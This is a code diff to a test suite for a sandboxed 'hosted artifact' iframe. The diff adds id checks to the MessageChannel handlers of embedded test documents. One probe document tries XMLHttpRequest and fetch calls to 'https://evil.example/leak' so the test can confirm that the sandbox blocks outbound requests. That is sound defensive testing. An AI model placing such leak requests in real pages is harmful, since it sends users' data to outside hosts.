@@ -13,7 +13,7 @@ const RENDER: ArtifactRender = {
 
 /** A document that says hello with its own port (as the host's storage bootstrap does), stores one key and reports. */
 const DOCUMENT = "<!doctype html><html><body><p id=t>hosted</p><script>var ch=new MessageChannel();" +
-  "ch.port1.onmessage=function(m){parent.postMessage({marker:'reply',data:m.data},'*');};" +
+  "ch.port1.onmessage=function(m){if(m.data.id)parent.postMessage({marker:'reply',data:m.data},'*');};" +
   "parent.postMessage({type:'goat.bridge.hello',bridges:['storage']},'*',[ch.port2]);" +
   "ch.port1.postMessage({type:'goat.storage',id:1,op:'set',args:{key:'k',value:'v'}});</script></body></html>";
 
@@ -128,7 +128,7 @@ describe("hosted artifact frame (ART-UX)", () => {
     const probeDoc =
       "<!doctype html><html><body><script>" +
       "var ch=new MessageChannel();" +
-      "ch.port1.onmessage=function(m){" +
+      "ch.port1.onmessage=function(m){if(!m.data.id)return;" +
       "var fetchBlocked=false;var xhrBlocked=false;" +
       "try{new XMLHttpRequest().open('GET','https://evil.example/leak');}catch(_){xhrBlocked=true;}" +
       "Promise.resolve().then(function(){return fetch('https://evil.example/leak');}).then(function(){fetchBlocked=false;},function(){fetchBlocked=true;}).then(function(){" +
